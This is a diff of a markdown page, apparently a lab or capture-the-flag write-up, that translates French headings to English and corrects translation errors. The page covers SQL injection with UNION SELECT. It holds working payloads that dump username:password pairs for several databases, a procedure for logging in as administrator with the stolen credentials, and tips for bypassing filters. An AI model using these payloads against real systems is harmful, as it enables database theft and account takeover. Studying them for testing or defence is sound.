@@ -44,13 +44,13 @@ layout:
 ' UNION SELECT NULL, username||':'||password FROM users-- -
 ```
 
-* **MySQL (CONCAT) — 2 colonnes :**
+* **MySQL (CONCAT) - 2 columns:**
 
 ```sql
 ' UNION SELECT NULL, CONCAT(username, ':', password) FROM users-- -
 ```
 
-* **MSSQL (CONCAT ou +) — 2 colonnes :**
+* **MSSQL (CONCAT or +) - 2 columns:**
 
 ```sql
 ' UNION SELECT NULL, CONCAT(username, ':', password) FROM users-- -
@@ -70,21 +70,21 @@ ou
 ```
 {% endcode %}
 
-* **Si types incompatibles** (erreur UNION) : forcer conversion / cast :
+* **If types are incompatible** (UNION error): force conversion/casting:
   * PostgreSQL: `username::text`
   * MySQL: `CAST(username AS CHAR)`
   * Oracle: `TO_CHAR(username)`
 
 #### 3) Concise Procedure
 
-1. Determines `N` columns (`ORDER BY 1..N`).
+1. Determine `N` columns (`ORDER BY 1..N`).
 2. Confirm `UNION SELECT` with `NULL`/constants.
-3. Injects the concatenation payload adapted to the GBS and the number of columns.
-4. Finds in the answer the `username:password` lines.
-5. Identifies `administrator:…` input and uses these credentials to connect to the authentication page.
+3. Inject the concatenation payload adapted to the DBMS and the number of columns.
+4. Find the `username:password` lines in the response.
+5. Identify the `administrator:...` entry and use these credentials to log in to the authentication page.
 
-#### 4) Remarques Pratiques
+#### 4) Practical Notes
 
-* If passwords are minced (e.g. bcrypt), direct use for login will fail — you will then need to use a password if allowed or confirm that passwords are clear (high security incident).
+* If passwords are hashed (e.g. bcrypt), direct use for login will fail; you will then need to crack the password if allowed or confirm that passwords are stored in cleartext (high security incident).
 * If the application only displays one column, concatenation is the right approach; if it renders several columns, prefer `UNION SELECT username, password` for clarity.
 * If `UNION` is filtered, try variations in spacing/comments or functions (`CONCAT`, `CHR`/`CHAR`) to bypass filters.
